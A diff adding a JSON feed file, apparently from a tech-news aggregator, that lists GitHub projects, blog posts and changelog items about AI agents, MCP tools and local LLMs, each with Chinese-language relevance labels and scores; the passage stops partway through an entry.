@@ -1,0 +1,1637 @@
+[
+ {
+  "title": "mxhm11cr/WSM",
+  "url": "https://github.com/mxhm11cr/WSM",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 3812,
+  "language": "C++",
+  "topics": [],
+  "publishedAt": "2026-12-02T08:36:55Z",
+  "body": "Run macOS applications on your Windows desktop, with a background runtime and integrated app windows.\n\nREADME 節錄： WSM Windows Subsystem for macOS Like WSL — but for macOS apps. WSM brings macOS applications to your Windows desktop. Inspired by the convenience of WSL, it manages a virtualized macOS runtime in the background and presents supported apps in their own windows alongside your Windows applications. After setup, add an app through the WSM library or open a supported Mac installer from File Explorer. WSM integrates app windows with the Windows taskbar, offers Start menu and desktop shortcuts, and provides shared clipboard and Windows drive access. The runtime can pause when idle and resume when needed. > **Still in development — for users and media:** WSM is not yet fully stable or a finished product. Version 0.2.5 substantially improves setup, Xcode workflows, app windows and input, but bugs and compatibility limitations remain. Some apps or systems can still experience delays. Please keep these limitations in mind when trying or covering the project. Please search existing issues before opening a new one. Add useful details and diagnostics to an existing report when it matches your problem, rather than posting duplicates or repeated requests for updates. This project is still at the beginning: we need time to investigate, test and improve it. Thank you for giving us room to work and helping with clear, respectful reports. Download 0.2.5 · Getting started · Discord · ",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源開發工具，Windows 跑 macOS 應用的虛擬化專案"
+  },
+  "scores": [
+   48,
+   64
+  ],
+  "score": 56,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "nexu-io/opengame",
+  "url": "https://github.com/nexu-io/opengame",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 5670,
+  "language": "TypeScript",
+  "topics": [
+   "agent-skills",
+   "ai-agents",
+   "ai-game-generator",
+   "claude-code",
+   "codex",
+   "deepseek",
+   "deepseek-harness",
+   "dsh",
+   "game-development",
+   "game-engine",
+   "indie-game",
+   "local-first",
+   "mcp",
+   "mini-games",
+   "playable-ads",
+   "threejs",
+   "unity",
+   "unreal-engine",
+   "vibe-coding",
+   "wechat-minigame"
+  ],
+  "publishedAt": "2026-11-25T10:35:45Z",
+  "body": "The Super Game Agent — ship your first $100K game with AI. Unity & Unreal for 20+ coding agents (Claude Code, Codex, DeepSeek) with 100+ viral games to remix. Publish 3D & mini-games to TapTap, WeChat, Douyin, Telegram & itch.io, and playable ads to 9 networks (AppLovin, Meta, TikTok & more).\n\nREADME 節錄： The First Super Game Agent — Ship Your First $100K Game Quick Start · Agents · Playable Templates · Why OpenGame · Publish &amp; Monetize · Setup &amp; MCP · Community **English** · 简体中文 · 日本語 # Introducing OpenGame OpenGame is **the first open-source Super Game Agent** — turning **DeepSeek (DSH)**, **Claude Code**, **Codex**, or any of your local coding agents into an AI Unreal Engine / Unity and full-stack game studio. Go from a single idea to **AAA-grade 3D worlds** or **monetization-ready viral mini-games** in one end-to-end pipeline. - 🚀 **Build AAA-Grade 3D Games with Your Agent.** Drive full-stack 3D gameplay, art, music, and voice straight from **DeepSeek (DSH)**, **Claude**, **Codex**, or **Gemini** — from one prompt to playable 3D action, racing, and open-world games. - 🎮 **One-Click Remix & Re-style Any Game.** Start from **25 built-in playable templates** (3D, voxel, anime, pixel & 9:16 hits) with full editable source — keep proven mechanics while swapping characters, worlds, and art styles in minutes. - 💰 **Ship Your First $100K Game: Create → Verify → Monetize.** Automated logic checks, balance simulation, headless playtesting, covers, and gameplay trailers —",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源 AI 遊戲生成工具，整合 coding agent 與小遊戲開發"
+  },
+  "scores": [
+   40,
+   74
+  ],
+  "score": 57,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "kasonye/browser-pilot",
+  "url": "https://github.com/kasonye/browser-pilot",
+  "source": "GitHub Agent 技能",
+  "sourceId": "gh-agent",
+  "kind": "github",
+  "stars": 161,
+  "language": "TypeScript",
+  "topics": [],
+  "publishedAt": "2026-12-02T08:55:44Z",
+  "body": "Ultra-fast, high-accuracy native CDP interactive browser QA engine & MCP server for AI coding agents.\n\nREADME 節錄：# Browser-Pilot (`bp`) **English** | **简体中文** **Browser-Pilot (`bp`)** is an ultra-fast, high-accuracy, **zero-LLM-lock-in** interactive browser automation and QA verification engine built natively on **Chromium CDP** and **Firefox W3C WebDriver BiDi** (with zero Playwright, Puppeteer, or `geckodriver` dependencies). It turns any AI coding agent (**GitHub Copilot**, **Claude Code**, **OpenAI Codex**, **OpenCode**, **Cursor**, **Antigravity**) into an interactive human-like QA engineer—replacing brittle *\"write a blind test script $\\rightarrow$ crash on selector $\\rightarrow$ edit script $\\rightarrow$ re-run from step 1\"* loops with a persistent, real-time **`Observe -> Act -> Verify`** loop. --- ## Why Browser-Pilot? Traditional browser automation tools force AI coding agents into painful trade-offs: - **Blind Script Loops**: Guessing CSS/XPath selectors from source code fails repeatedly on dynamic modals, portals, hydration delays, and async state transitions. - **Pure Accessibility Tree Blindness**: Over 50% of real-world enterprise SPAs contain custom ` ` controls, icon buttons, or rich-text iframes without WAI-ARIA attributes—making them invisible to standard A11y-only MCP tools. - **Context Bloat & Latency**: Streaming 70+ MCP tool schemas and full-page DOM trees on every turn exhausts context windows and slows inference. - **Silent False Positives**: Standard",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源 CDP 瀏覽器自動化 MCP 伺服器，供 AI coding agent 使用"
+  },
+  "scores": [
+   53,
+   61
+  ],
+  "score": 57,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "The bitter lesson for agent memory",
+  "url": "https://hatchery.build/blog/the-bitter-lesson-for-agent-memory",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-06T00:06:28.000Z",
+  "body": "Article URL: https://hatchery.build/blog/the-bitter-lesson-for-agent-memory Comments URL: https://news.ycombinator.com/item?id=50779419 Points: 165 # Comments: 52",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "探討 AI agent 記憶機制，屬 Agent 開發範疇"
+  },
+  "scores": [
+   32,
+   25
+  ],
+  "score": 28,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Datasette Agent - an AI assistant for analyzing data in SQLite (Datasette Advent Day 4)",
+  "url": "https://simonwillison.net/2026/Dec/5/datasette-agent",
+  "source": "Simon Willison",
+  "sourceId": "simonw",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T23:57:34.000Z",
+  "body": "Datasette Agent - an AI assistant for analyzing data in SQLite (Datasette Advent Day 4) A video introduction to Datasette Agent , the AI assistant for Datasette that can help analyze and explore data held in a SQLite database. This demo also shows Datasette Agent's integration with Datasette Charts , including asking the agent to add annotations to a chart to explain a gap in the visualized data. I recorded the video using the agent.datasette.io preview instance, which you can sign in to with GitHub (authentication is there purely to discourage abuse) to try out Datasette Agent yourself. I've also updated the datasette.io homepage to show the advent calendar: Tags: sqlite , youtube , ai , datasette , generative-ai , llms , datasette-agent , datasette-charts",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "SQLite 資料分析的 AI 助理工具，與開發工具實質相關"
+  },
+  "scores": [
+   45,
+   58
+  ],
+  "score": 51,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Joint statement from OpenAI and Anthropic on recent advances in cryptography",
+  "url": "https://openai.com/index/joint-statement-recent-advances-cryptography",
+  "source": "OpenAI News",
+  "sourceId": "openai",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T09:00:00.000Z",
+  "body": "OpenAI and Anthropic report weaknesses in some cryptography used online and support faster adoption of NIST’s post-quantum standards, which are unaffected.",
+  "prefilter": {
+   "label": "BLOCK",
+   "reason": "密碼學政策聲明，屬一般科技新聞，與開發工具無關"
+  },
+  "scores": null,
+  "score": null,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Billing contact email verification is now available",
+  "url": "https://blog.github.com/changelog/2026-12-04-billing-contact-emails-need-verification",
+  "source": "GitHub Changelog",
+  "sourceId": "ghchangelog",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-04T23:13:59.000Z",
+  "body": "Billing email verification is now available as an additional guardrail for organizations and enterprise accounts. It helps confirm access to billing contact email addresses and gives admins visibilit… The post Billing contact email verification is now available appeared first on The GitHub Blog .",
+  "prefilter": {
+   "label": "BLOCK",
+   "reason": "GitHub 帳務信箱驗證，屬帳號管理非開發工具"
+  },
+  "scores": null,
+  "score": null,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "[AINews] Anthropic joins OpenAI and MAI to shows its Pretraining Curve.",
+  "url": "https://latent.space/p/ainews-anthropic-joins-openai-and-mai-to-shows-its-pretraining-curve",
+  "source": "Latent Space",
+  "sourceId": "latent",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T02:53:58.000Z",
+  "body": "December 4, 2026 — Is this loss?",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Anthropic／OpenAI 預訓練曲線，屬 AI 模型主題"
+  },
+  "scores": [
+   25,
+   28
+  ],
+  "score": 26,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "gamingwithhomie/larp",
+  "url": "https://github.com/gamingwithhomie/larp",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 2647,
+  "language": "HLSL",
+  "topics": [],
+  "publishedAt": "2026-12-05T11:09:19Z",
+  "body": "larp (CNF Build) - GPL-3.0-or-later Xbox Series to Windows D3D12 compatibility layer source (commit 1c2a608). No game files, code, or assets.\n\nREADME 節錄：# larp (Community Enhanced Fork) A modified version of VIctory, a compatibility layer that runs an Xbox Series title natively on Windows from files the user supplies. **This repository contains no game files, code or assets.** You need your own copy of the game. It is not affiliated with or endorsed by the game's developer or publisher. > **Community & Backup Channel (Fluxer):** Join **https://fluxer.gg/AIsq2bg7** for release announcements, AMD/Linux testing, troubleshooting, and backup updates. > > **Codeberg Mirror (backup if GitHub is unavailable):** **https://codeberg.org/gamingwithhomie/larp** — same code, branches, tags, and release ZIPs (`larp-v1.0.11-windows-nvidia.zip`, `larp-v1.0.11-linux-proton.zip`, `larp-v1.0.11-windows-amd.zip`). --- ## Documentation Hub | Guide | What It Covers | |---|---| | **Releases — Which One Do I Download?** | Stable vs AMD channels, FULL vs UPDATE zips, updating without recompiling shaders, verifying SHA-256 | | **Setup, Quick Start & Save Migration** | Required `Larp\\` folder structure, `nv-profile`, VRAM presets (`series-s` vs `series-x`), laptop iGPU fix, save transfers, AmericasLauncher | | **Troubleshooting, Exit Codes & Crash Offsets** | Instant fixes for `-2005270523`, `-1073741819` (AMD), `-1073740791` (`WaterTarget`), `-2147483645` (`+0x3e42541`, `+0x247af2d`, etc.) | | **Contro",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "開源D3D12相容層專案，涉HLSL著色器與開發工具"
+  },
+  "scores": [
+   38,
+   47
+  ],
+  "score": 42,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "meka-im/google-trends-for-agent",
+  "url": "https://github.com/meka-im/google-trends-for-agent",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 272,
+  "language": "TypeScript",
+  "topics": [
+   "ai-agents",
+   "apify",
+   "cli",
+   "deepseek-harness",
+   "deepseek-harness-plugin",
+   "dsh-plugin",
+   "google-trends",
+   "mcp",
+   "mcp-server",
+   "model-context-protocol",
+   "npm",
+   "pytrends",
+   "pytrends-alternative",
+   "search-volume",
+   "seo",
+   "typescript"
+  ],
+  "publishedAt": "2026-11-25T12:20:21Z",
+  "body": "Open-source (MIT) pytrends alternative for AI agents, CLI & MCP — calibrated daily search volume via 59 Google Ads anchors\n\nREADME 節錄： Free, open-source (MIT) pytrends alternative for AI agents, CLI &amp; MCP — real daily search volume calibrated via 59 Google Ads anchors. English | 简体中文 | 日本語 | Interactive Demo &amp; 59 Anchors | X (@hey_boyce) = 20\"> `google-trends-for-agent` (`gtfa`) is a modern open-source (MIT) alternative to the archived `pytrends` library, built for AI agents, CLI workflows, and MCP clients. Instead of raw 0–100 relative curves or frequent HTTP 429 failures, it returns a stable JSON envelope, **calibrated daily search volume estimates** (using 59 public Google Ads anchors), charts, and explicit error codes. Real snapshot output, trimmed. The full envelope also includes the series, primary and 7-day traffic blocks, related-query context, warnings, and metadata. > [!WARNING] > **Unofficial. Not affiliated with or endorsed by Google.** This project calls undocumented public Google Trends web endpoints that can change or fail without notice, and use may conflict with Google's Terms of Service. Use it for light, interactive analysis, not bulk scraping or an SLA. ## Quick start (Node.js 20+) Run immediately with `npx` on your own local IP (**`$0` unlimited** — also honors your own `HTTPS_PROXY` / `HTTP_PROXY` with zero quota cap): ```sh npx -y -p google-trends-for-agent gtfa snapshot Sora --geo US --json --pretty ``` Or install globally from npm (`google-tre",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Google Trends 查詢 CLI／MCP 工具，供 AI agent 開發使用"
+  },
+  "scores": [
+   62,
+   62
+  ],
+  "score": 62,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "minpeter/agent-iphone",
+  "url": "https://github.com/minpeter/agent-iphone",
+  "source": "GitHub Agent 技能",
+  "sourceId": "gh-agent",
+  "kind": "github",
+  "stars": 142,
+  "language": null,
+  "topics": [],
+  "publishedAt": "2026-12-04T10:03:51Z",
+  "body": "Let AI agents control a real iPhone from Linux. Read the screen, tap buttons, and type text over USB or Wi-Fi with the CLI or MCP server.\n\nREADME 節錄： # agent-iphone **Linux-native CLI & MCP server for controlling a physical iPhone over USB or no-root Wi-Fi CoreDevice.** No Mac. No Xcode. No Apple Developer account. No WebDriverAgent. No jailbreak. No root. No extra hardware. --- ### What's Coming - **Pure Linux, Wireless Physical iPhone Control** — Userspace CoreDevice RSD tunnel over USB or Wi-Fi with persistent keep-awake daemon, `ScreenCaptureService`, CoreDevice HID touch/keyboard, and IME-safe Unicode/Korean pasteboard input. - **Set-of-Mark UI Perception (`--som`)** — Local in-memory ONNX pipeline (`RapidOCR` + `OmniParser`) + DTX Accessibility spatial binding that turns text, Liquid Glass capsules, and textless icons into `0001..00NN` (`@e1..@eN`) targets — letting fast, low-cost models operate complex mobile UIs without coordinate guessing. - **Safe on Real Personal Devices** — Read-only by default, `wait-auth` handoff for Face ID / 2FA, incoming-call & push-banner guards, financial action gates, and instant human takeover (`pause` / `resume`). - **CLI + MCP Out of the Box** — Works directly with Claude Code, Codex, Cursor, Antigravity, or plain shell scripts. ```bash # Coming soon uvx agent-iphone observe --som agent-iphone tap 0004 --observe-after --som ``` --- > **Status:** Currently in private dogfooding on Linux + physical iPhones. > Source release & PyPI package",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "MCP/CLI 讓 Agent 控制 iPhone，與開發工具相關"
+  },
+  "scores": [
+   28,
+   35
+  ],
+  "score": 31,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "RSS Still Works",
+  "url": "https://toolbox.rss.here.now",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T21:37:19.000Z",
+  "body": "Article URL: https://toolbox.rss.here.now/ Comments URL: https://news.ycombinator.com/item?id=50778105 Points: 274 # Comments: 94",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "RSS 工具屬網頁與開發工具範疇，可作機器人抓取來源"
+  },
+  "scores": [
+   24,
+   42
+  ],
+  "score": 33,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "datasette-llm 0.2a0",
+  "url": "https://simonwillison.net/2026/Dec/5/datasette-llm",
+  "source": "Simon Willison",
+  "sourceId": "simonw",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T23:12:52.000Z",
+  "body": "Release: datasette-llm 0.2a0 Installing Datasette Agent always pulls in the datasette-llm dependency, which itself pulls in LLM . datasette-llm now adds a datasette llm sub-command to Datasette which makes all of the standard LLM commands available. This means that you can configure an API key like this: datasette llm keys set openai # Paste key here Previously you needed to use LLM directly, but if you had installed Datasette using Homebrew or uv tool install datasette followed by the plugin then LLM would not be on your $PATH . Tags: llm , datasette , generative-ai , datasette-agent , ai , llms",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Datasette 的 LLM 外掛開發工具"
+  },
+  "scores": [
+   30,
+   18
+  ],
+  "score": 24,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "New GitHub Apps and OAuth apps require expiring user tokens",
+  "url": "https://blog.github.com/changelog/2026-12-04-require-expiring-user-tokens-for-new-github-apps-and-oauth-apps-ga-ga",
+  "source": "GitHub Changelog",
+  "sourceId": "ghchangelog",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-04T22:59:55.000Z",
+  "body": "Starting January 5, 2027, newly registered GitHub Apps and OAuth apps support only expiring user access tokens. Tokens issued before then aren't affected. The post New GitHub Apps and OAuth apps require expiring user tokens appeared first on The GitHub Blog .",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "GitHub 開發平台權杖政策變更"
+  },
+  "scores": [
+   28,
+   38
+  ],
+  "score": 33,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "openai/mcpfs",
+  "url": "https://github.com/openai/mcpfs",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1846,
+  "language": "Rust",
+  "topics": [],
+  "publishedAt": "2026-12-01T22:52:12Z",
+  "body": "MCP Filesystem Tools\n\nREADME 節錄：# mcpfs Expose one or more MCP servers as a read-only filesystem. Mount it locally with Linux FUSE or serve it to a Linux guest over vhost-user virtio-fs. Open resource and skill files with normal Unix tools. Run each mounted tool as a shell command with named options or JSON input. **mcpfs is a developer demo and is not production ready. Only use it with MCP servers you trust.** Mounting a server processes its catalog immediately, before you open a file or run a tool. A slow or faulty server can delay startup for every server on the same mount. ## Build From the repository root on Linux, build all three binaries with Rust and Cargo. The TLS backend needs a C compiler, `pkg-config`, and OpenSSL development headers. ```sh cargo build --workspace --locked --release ``` The binaries are `target/release/mcpfs-fusefs` (local mounts), `target/release/mcpfs-virtiofs` (VM backend), and `target/release/mcpfs` (guest helper). ## Examples To try mcpfs on a FUSE-capable host, run the single-server demo. It mounts the bundled Python fixture, reads a resource and a skill, invokes a tool, and unmounts on exit. ```sh ./examples/fuse-single/run.sh ``` | Adapter | One MCP server | Multiple MCP servers | | --- | --- | --- | | FUSE | fuse-single | fuse-multi | | QEMU virtio-fs | qemu-single | qemu-multi | ## Mount with FUSE Run these commands from the repository root on Linux. For an unprivileged mount, the user needs access to `/dev/fuse` and the FUSE 3 `fusermou",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "OpenAI 開源 MCP 檔案系統工具，與 MCP 及開發工具直接相關"
+  },
+  "scores": [
+   50,
+   67
+  ],
+  "score": 58,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "MopMonkAI/MopMonk-DS-1.0-Preview",
+  "url": "https://github.com/MopMonkAI/MopMonk-DS-1.0-Preview",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 260,
+  "language": null,
+  "topics": [],
+  "publishedAt": "2026-11-28T03:18:56Z",
+  "body": "MopMonk-DS-1.0-Preview: Cybersecurity-specialized LLM built on DeepSeek V4.1 Flash\n\nREADME 節錄：# MopMonk-DS-1.0-Preview MopMonk-DS-1.0-Preview is a cybersecurity-specialized large language model built on DeepSeek V4.1 Flash, a 40-layer mixture-of-experts model. Through large-scale domain data construction and specialized post-training, it focuses on **Offensive Cyber Capabilities**, advancing the model's proficiency in deep vulnerability discovery, vulnerability analysis, and exploit development. MopMonk pushes general-purpose LLMs beyond security knowledge comprehension and vulnerability detection toward complex exploitation and autonomous security task execution. ## Training Pipeline MopMonk is built through a two-stage training pipeline: 1. **Continuous Pre-Training (CPT)** on domain corpora spanning binary and web vulnerability analysis, using standard next-token prediction with general-capability replay to prevent catastrophic forgetting. 2. **Supervised Fine-Tuning (SFT)** on validated agent trajectories produced by an offline structured knowledge transfer pipeline, where the base model distills expert demonstrations into structured guidance and independently generates diverse, non-imitative solving trajectories in live environments. ### Training System Long-context full-parameter SFT on a 40-layer MoE requires distributing both sequence computation and expert state. Our NeMo-based system combines FSDP2, context parallelism, expert parallelism (HybridEP/DeepEP), TileLang",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "基於 DeepSeek 的資安專門開源 LLM 專案，與 AI 模型實質相關"
+  },
+  "scores": [
+   22,
+   32
+  ],
+  "score": 27,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "ethanplusai/designtaste",
+  "url": "https://github.com/ethanplusai/designtaste",
+  "source": "GitHub Agent 技能",
+  "sourceId": "gh-agent",
+  "kind": "github",
+  "stars": 131,
+  "language": "JavaScript",
+  "topics": [
+   "ai-agents",
+   "chatgpt",
+   "claude-code",
+   "codex",
+   "curated-list",
+   "cursor",
+   "design-gallery",
+   "design-inspiration",
+   "design-systems",
+   "design-taste",
+   "frontend",
+   "mcp",
+   "mcp-server",
+   "model-context-protocol",
+   "moodboard",
+   "open-source",
+   "ui-design",
+   "web-design"
+  ],
+  "publishedAt": "2026-12-03T08:39:35Z",
+  "body": "Curated website design inspiration gallery, open zero-auth MCP server for AI agents, and shareable moodboard lists.\n\nREADME 節錄： DesignTaste Curated website design inspiration for humans and the agents that build for them. 274+ hand-picked websites in a fast, dark-studio gallery — paired with an open, zero-auth MCP server and shareable moodboard IDs so Cursor, Claude Code, Codex and ChatGPT can inspect real visual references while they build. **Want to browse it live or connect your agent right now? designtaste.wtf is free, open, and needs no account.** ## Why it exists Coding agents can write clean code, but ask them to design a landing page from a blank prompt and you usually get the same generic SaaS template. Describing taste in adjectives rarely works; showing three real websites that nail the layout, pacing and restraint works immediately. DesignTaste keeps a curated library of 274+ standout websites across 8 categories — and exposes the entire library over an **open remote MCP server** so you and your agent look at the same references: > Search DesignTaste for dark developer tool landing pages with clean typography. > > Use my DesignTaste saved list `dt_k8x4m2p9` via the DesignTaste MCP as visual direction for this homepage. > > Inspect Linear and Stripe on DesignTaste with their thumbnails and break down their layout hierarchy before writing CSS. ## Connect the Open MCP No account, no API key, and nothing to install locally. Point any MCP client at `https://designtaste",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "網站設計靈感庫＋免認證 MCP，供 coding agent 參考視覺"
+  },
+  "scores": [
+   60,
+   70
+  ],
+  "score": 65,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "OpenBridge, a modern standard for industrial UIs",
+  "url": "https://www.openbridge.no",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T21:31:51.000Z",
+  "body": "Article URL: https://www.openbridge.no Comments URL: https://news.ycombinator.com/item?id=50778049 Points: 225 # Comments: 38",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "工業 UI 標準，與前端開發相關"
+  },
+  "scores": [
+   19,
+   25
+  ],
+  "score": 22,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Quoting Joint statement from OpenAI and Anthropic",
+  "url": "https://simonwillison.net/2026/Dec/5/joint-statement-from-openai-and-anthropic",
+  "source": "Simon Willison",
+  "sourceId": "simonw",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T18:13:53.000Z",
+  "body": "In recent months, while testing unreleased models, researchers at OpenAI and Anthropic separately found weaknesses in some of the cryptography that protects the internet. The weaknesses are in the underlying mathematics and have always existed. These findings do not affect NIST’s post-quantum standards and they aren’t an immediate threat to the public. [...] We strongly support the government’s call⁠ to speed up the move to post-quantum cryptography—the new standards rely on different math principles that do not share the same weaknesses. These weaknesses are also unrelated to Anthropic’s recent papers on lattice cryptography⁠ . &mdash; Joint statement from OpenAI and Anthropic , on recent advances in cryptography Tags: anthropic , ai-security-research , openai , cryptography , ai",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "AI 模型發現密碼學弱點，屬 AI 安全研究"
+  },
+  "scores": [
+   43,
+   43
+  ],
+  "score": 43,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "Copilot usage metrics API adds user pull request activity",
+  "url": "https://blog.github.com/changelog/2026-12-04-copilot-usage-metrics-api-adds-pull-request-activity-to-user-reports",
+  "source": "GitHub Changelog",
+  "sourceId": "ghchangelog",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-04T22:38:42.000Z",
+  "body": "The user-level 1-day and 28-day reports in the Copilot usage metrics API now include pull request activity for enterprises and organizations. Each user row includes a pull_requests object showing how… The post Copilot usage metrics API adds user pull request activity appeared first on The GitHub Blog .",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "Copilot 用量 API 更新，與 AI 開發工具相關"
+  },
+  "scores": [
+   2,
+   8
+  ],
+  "score": 5,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "luka0x12/Lyra",
+  "url": "https://github.com/luka0x12/Lyra",
+  "source": "GitHub 新專案",
+  "sourceId": "gh-new",
+  "kind": "github",
+  "stars": 1652,
+  "language": "Python",
+  "topics": [],
+  "publishedAt": "2026-12-02T20:52:39Z",
+  "body": "A 326M-parameter decoder-only Transformer trained from scratch on 6.4B tokens using a single RTX 3060 Ti. Includes the full pretraining, SFT, and inference pipeline.\n\nREADME 節錄：# Lyra-326M A 326M-parameter decoder-only Transformer trained from scratch on 6.4B tokens, on a single NVIDIA RTX 3060 Ti (8 GB VRAM), by a 14-year-old in Serbia. This repository contains the complete pipeline: data streaming, pretraining, supervised fine-tuning (SFT), and the custom terminal chat interface. **Model Weights:** - Base Model: luka0x12/Lyra-326M-base - Instruct Model: luka0x12/Lyra-326M-Instruct ## The Build - **Pretraining (PTL-1):** 195,312 steps on a mixture of FineWeb-Edu (70%), Cosmopedia v2 (20%), and Python-Edu (10%). Reached a validation loss of 2.32 nats (perplexity 10.19). - **SFT (Second Voice):** ~78k examples using length-bucketed batches and assistant-only loss masking. Taught the base model to answer questions, refuse gracefully, and stop rambling. - **Hardware:** One RTX 3060 Ti, 32 GB system RAM. Sustained ~10,000 tok/s during pretraining. Total wall-clock time: ~180 hours. Total energy: ~57 kWh. ## Repository Structure ```text Lyra/ ├── model.py # Custom GPT architecture (RMSNorm, SwiGLU, QK-norm, residual scaling) ├── data.py # Streaming pretraining data builder (crash-safe, zero-copy memmap) ├── train.py # Pretraining loop with custom TUI dashboard and VRAM management ├── sft_data.py # SFT corpus builder (normalizes schemas, applies loss masks) ├── instruct.py # SFT tr",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "從零訓練 326M 開源 Transformer 的完整流程與程式碼"
+  },
+  "scores": [
+   65,
+   56
+  ],
+  "score": 60,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "enwove/flyx",
+  "url": "https://github.com/enwove/flyx",
+  "source": "GitHub DSH 生態",
+  "sourceId": "gh-dsh",
+  "kind": "github",
+  "stars": 252,
+  "language": "C++",
+  "topics": [
+   "anthropic-api",
+   "cpp",
+   "cuda",
+   "gguf",
+   "inference",
+   "llm",
+   "local-llm",
+   "long-context",
+   "openai-api",
+   "speculative-decoding"
+  ],
+  "publishedAt": "2026-11-23T08:48:17Z",
+  "body": "FLYX is a Zero-dependency local LLM inference engine in a ~50 MB binary — native long context, tuned per GPU, built-in speculative decoding and web dashboard.\n\nREADME 節錄： English · 中文 · 日本語 · 한국어 · Español · Français · Deutsch --- Quick Start · Performance · Models · CLI &amp; API · llms.txt **FLYX** is a zero-dependency local LLM engine that fits in a single ~66 MB Windows `.exe` — fast speculative decoding, native long context, tuned per GPU, no setup required. Run supported GGUF models as they are and serve them to your browser, scripts, and coding agents over OpenAI- and Anthropic-compatible APIs. Built-in web dashboard: model management, chat, live throughput, memory breakdown, and one-click agent setup. ## Key Features - **Up to 6× faster generation** — Built-in speculative decoding (MTP, DFlash2, DSpark, and prompt lookup): **565.5 tok/s** on Qwen3.8-27B and **438.9 tok/s** on Inkling-2-Mini on an RTX 5090 (Performance). - **Up to 1M native context on a consumer PC** — Runs Inkling-2-Mini at 1M context on 16 GB VRAM + 32 GB RAM. - **Flash-Next QSA on 16 GB VRAM + 32 GB-class host memory** — Qwen3.8-Flash-Next UD-IQ1_S ran at 352,256 tokens of configured context on Linux with 28.7 GiB of available host memory at launch. Measured setup and memory limits. - **Tuned per GPU, zero manual flags** — Ships measured kernel tuning tables for 16 NVIDIA GPUs and automatically sizes context length, K/V precision, and GPU/RAM placement from available memory. No guessing offload coun",
+  "prefilter": {
+   "label": "PASS",
+   "reason": "本地 LLM 推理引擎，支援 GGUF 與 coding agent 相容 API"
+  },
+  "scores": [
+   78,
+   49
+  ],
+  "score": 63,
+  "picked": false,
+  "promptVersion": "118d0780"
+ },
+ {
+  "title": "The need for at least a third mobile OS option",
+  "url": "https://blog.ovalerio.net/archives/3359",
+  "source": "Hacker News",
+  "sourceId": "hn",
+  "kind": "rss",
+  "stars": null,
+  "language": null,
+  "topics": null,
+  "publishedAt": "2026-12-05T19:30:07.000Z",
